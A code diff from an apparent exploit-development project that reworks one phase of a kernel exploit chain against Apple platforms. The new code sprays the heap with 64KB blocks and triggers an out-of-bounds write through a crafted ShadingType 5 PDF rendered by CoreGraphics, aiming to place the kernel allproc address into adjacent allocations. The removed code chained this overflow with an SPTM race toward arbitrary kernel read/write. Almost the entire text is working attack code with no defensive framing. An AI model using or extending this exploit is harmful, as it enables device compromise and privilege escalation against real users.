@@ -33952,121 +33952,112 @@ void r564_targeted_exploit(void) {
          race_wins * 100.0 / race_attempts);
     rlog("  Toggle iterations: %d\n\n", s_toggle_count);
 
-    /* ---- Phase 4: Combined exploit — if race works, write fake objects ---- */
-    rlog("--- Phase 4: Combined SPTM + heap corruption ---\n");
-    if (race_wins > 0) {
-        rlog("  SPTM race confirmed! Attempting combined primitive...\n");
+    /* ---- Phase 4: Large 64KB spray + OOB corruption ---- */
+    rlog("--- Phase 4: Large 64KB spray + controlled OOB ---\n");
+    rlog("  SPTM race: %d/%d (%.1f%%)\n", race_wins, race_attempts,
+         race_wins * 100.0 / race_attempts);
 
-        /* Make race page writable via race, write controlled data */
-        mach_vm_protect(mach_task_self(), race_page, 0x4000, FALSE, VM_PROT_READ | VM_PROT_WRITE);
+    /* Round 563 showed corruption hits block[63]/64 — near the END.
+       The CGShading internal buffer lands AFTER our spray in the heap.
+       Strategy: spray 256 blocks, DON'T free any. The CGShading alloc
+       will land right after the last block. When it overflows, it
+       writes into the NEXT malloc chunk — which is one of our blocks
+       IF we keep them all allocated (the overflow goes forward). */
 
-        /* Build a 64KB spray with pointers to our race page */
-        #define P4_SPRAY 48
-        uint8_t *p4_blocks[P4_SPRAY];
-        int p4_allocated = 0;
+    #define P4_SPRAY 256
+    uint8_t *p4_blocks[P4_SPRAY];
+    int p4_allocated = 0;
 
-        for (int i = 0; i < P4_SPRAY; i++) {
-            p4_blocks[i] = (uint8_t *)malloc(65536);
-            if (!p4_blocks[i]) continue;
-            memset(p4_blocks[i], 0xEE, 65536);
-            /* Put sentinel at start */
-            *(uint32_t *)(p4_blocks[i]) = 0xDADA0000 | i;
-            /* Put race_page address at known offsets — these represent
-               pointers in a fake kernel object that we want the OOB
-               to redirect to our controlled page */
-            for (int off = 8; off < 128; off += 8) {
-                *(uint64_t *)(p4_blocks[i] + off) = race_page;
+    rlog("  Spraying %d x 64KB blocks...\n", P4_SPRAY);
+    for (int i = 0; i < P4_SPRAY; i++) {
+        p4_blocks[i] = (uint8_t *)malloc(65536);
+        if (!p4_blocks[i]) continue;
+        memset(p4_blocks[i], 0xCC, 65536);
+        *(uint32_t *)(p4_blocks[i]) = 0xDADA0000 | i;
+        *(uint32_t *)(p4_blocks[i] + 65532) = 0xDEAD0000 | i;
+        p4_allocated++;
+    }
+    rlog("  Allocated: %d/%d\n", p4_allocated, P4_SPRAY);
+
+    /* Trigger OOB with controlled value at target_index=1 */
+    rlog("  Triggering ShadingType 5 OOB (nout=2000, target=allproc)...\n");
+    CFDataRef pdf3 = pdf_build_shading_pdf(130, 2, 2000, 1, allproc_slid, 0);
+    CGDataProviderRef dp3 = CGDataProviderCreateWithCFData(pdf3);
+    CGPDFDocumentRef doc3 = CGPDFDocumentCreateWithProvider(dp3);
+    if (doc3) {
+        CGPDFPageRef page3 = CGPDFDocumentGetPage(doc3, 1);
+        if (page3) {
+            CGColorSpaceRef cs3 = CGColorSpaceCreateDeviceRGB();
+            uint32_t *px3 = (uint32_t *)calloc(64 * 64, 4);
+            CGContextRef ctx3 = CGBitmapContextCreate(px3, 64, 64, 8, 64*4, cs3,
+                (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
+            CGContextDrawPDFPage(ctx3, page3);
+            CGContextRelease(ctx3);
+            CGColorSpaceRelease(cs3);
+            free(px3);
+        }
+        CGPDFDocumentRelease(doc3);
+    }
+    CGDataProviderRelease(dp3);
+    CFRelease(pdf3);
+
+    /* Check ALL blocks for corruption */
+    int p4_corrupted = 0;
+    int p4_has_allproc = 0;
+    int p4_has_1_0 = 0;
+    for (int i = 0; i < P4_SPRAY; i++) {
+        if (!p4_blocks[i]) continue;
+        uint32_t head = *(uint32_t *)p4_blocks[i];
+        uint32_t expected = 0xDADA0000 | i;
+        if (head != expected) {
+            p4_corrupted++;
+            uint64_t first_qw = *(uint64_t *)p4_blocks[i];
+            rlog("  Block[%d] CORRUPTED: first qword = 0x%llx\n",
+                 i, (unsigned long long)first_qw);
+
+            /* Check for 1.0 pattern (default overflow value) */
+            if (first_qw == 0x3FF0000000000000ULL) {
+                p4_has_1_0++;
             }
-            p4_allocated++;
-        }
-
-        /* Free alternating */
-        for (int i = 0; i < P4_SPRAY; i += 2) {
-            free(p4_blocks[i]);
-            p4_blocks[i] = NULL;
-        }
-
-        /* Trigger OOB — write controlled double values that happen to
-           represent valid kernel pointers when reinterpreted */
-        /* Use target_index to place a specific 8-byte value at the
-           start of the overflow region. We want to overwrite the
-           sentinel (first 4 bytes) of the adjacent block. */
-        uint64_t fake_ptr_bits;
-        double fake_as_double;
-        /* allproc address reinterpreted as a double */
-        fake_ptr_bits = allproc_slid;
-        memcpy(&fake_as_double, &fake_ptr_bits, 8);
-
-        /* The first overflow output (index 1, since index 0 is the
-           colorspace component) writes at the very start of the
-           adjacent block. Use target_index=1 to place allproc there. */
-        CFDataRef pdf3 = pdf_build_shading_pdf(130, 2, 2000, 1, allproc_slid, 0);
-        CGDataProviderRef dp3 = CGDataProviderCreateWithCFData(pdf3);
-        CGPDFDocumentRef doc3 = CGPDFDocumentCreateWithProvider(dp3);
-        if (doc3) {
-            CGPDFPageRef page3 = CGPDFDocumentGetPage(doc3, 1);
-            if (page3) {
-                CGColorSpaceRef cs3 = CGColorSpaceCreateDeviceRGB();
-                uint32_t *px3 = (uint32_t *)calloc(64 * 64, 4);
-                CGContextRef ctx3 = CGBitmapContextCreate(px3, 64, 64, 8, 64*4, cs3,
-                    (CGBitmapInfo)kCGImageAlphaPremultipliedLast);
-                CGContextDrawPDFPage(ctx3, page3);
-                CGContextRelease(ctx3);
-                CGColorSpaceRelease(cs3);
-                free(px3);
+            /* Check for allproc address */
+            if (first_qw == allproc_slid) {
+                p4_has_allproc++;
+                rlog("    *** allproc ADDRESS WRITTEN at block[%d]! ***\n", i);
             }
-            CGPDFDocumentRelease(doc3);
-        }
-        CGDataProviderRelease(dp3);
-        CFRelease(pdf3);
-
-        /* Check which blocks got corrupted with our controlled value */
-        int p4_corrupted = 0;
-        int p4_has_allproc = 0;
-        for (int i = 1; i < P4_SPRAY; i += 2) {
-            if (!p4_blocks[i]) continue;
-            uint32_t head = *(uint32_t *)p4_blocks[i];
-            uint32_t expected = 0xDADA0000 | i;
-            if (head != expected) {
-                p4_corrupted++;
-                /* Check if allproc address was written */
-                uint64_t first_qw = *(uint64_t *)p4_blocks[i];
-                rlog("  Block[%d] CORRUPTED: first qword = 0x%llx\n",
-                     i, (unsigned long long)first_qw);
-                if (first_qw == allproc_slid) {
-                    p4_has_allproc++;
-                    rlog("    *** allproc ADDRESS SUCCESSFULLY WRITTEN! ***\n");
-                }
-                /* Check if any qword contains a kernel pointer */
-                uint64_t *qw = (uint64_t *)p4_blocks[i];
-                for (int q = 0; q < 16; q++) {
-                    if ((qw[q] & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
-                        rlog("    qword[%d] = 0x%llx (kernel ptr!)\n",
-                             q, (unsigned long long)qw[q]);
-                    }
+            /* Dump first 128 bytes of corrupted block */
+            rlog("    first 128 bytes:\n      ");
+            for (int b = 0; b < 128; b++) {
+                rlog("%02x ", p4_blocks[i][b]);
+                if ((b & 15) == 15 && b < 127) rlog("\n      ");
+            }
+            rlog("\n");
+            /* Check all qwords for kernel pointers */
+            uint64_t *qw = (uint64_t *)p4_blocks[i];
+            for (int q = 0; q < 32; q++) {
+                if ((qw[q] & 0xFFFFFF0000000000ULL) == 0xFFFFFFF000000000ULL) {
+                    rlog("    qword[%d] = 0x%llx (kernel ptr!)\n",
+                         q, (unsigned long long)qw[q]);
                 }
             }
         }
+    }
 
-        rlog("  Phase 4 corrupted blocks: %d/%d\n", p4_corrupted, P4_SPRAY/2);
-        rlog("  Blocks with allproc written: %d\n", p4_has_allproc);
+    rlog("  Corrupted blocks: %d/%d\n", p4_corrupted, p4_allocated);
+    rlog("  Blocks with 1.0 pattern: %d\n", p4_has_1_0);
+    rlog("  Blocks with allproc: %d\n", p4_has_allproc);
 
+    if (p4_corrupted > 0) {
+        rlog("\n  *** HEAP CORRUPTION CONFIRMED IN CONTROLLED SPRAY ***\n");
         if (p4_has_allproc > 0) {
-            rlog("\n  *** CONTROLLED KERNEL ADDRESS WRITE ACHIEVED ***\n");
-            rlog("  The heap overflow can place arbitrary 8-byte values\n");
-            rlog("  at the start of an adjacent 64KB allocation.\n");
-            rlog("  Combined with SPTM race (%.1f%% success), this gives:\n",
-                 race_wins * 100.0 / race_attempts);
-            rlog("  1. SPTM race → write to RO pages in our process\n");
-            rlog("  2. Heap corruption → redirect pointers to our controlled page\n");
-            rlog("  3. kernel_task pointer at known location → arbitrary K R/W\n");
+            rlog("  *** CONTROLLED VALUE (allproc) WRITTEN! ***\n");
+            rlog("  This means we can write arbitrary 8-byte values\n");
+            rlog("  into adjacent 64KB allocations.\n");
         }
+    }
 
-        /* Cleanup */
-        for (int i = 1; i < P4_SPRAY; i += 2) free(p4_blocks[i]);
-    } else {
-        rlog("  SPTM race did not succeed in %d attempts\n", race_attempts);
-        rlog("  This may work with more attempts or timing adjustments\n");
+    /* Cleanup */
+    for (int i = 0; i < P4_SPRAY; i++) {
+        if (p4_blocks[i]) free(p4_blocks[i]);
     }
 
     /* ---- Phase 5: proc scan via sysctl ---- */
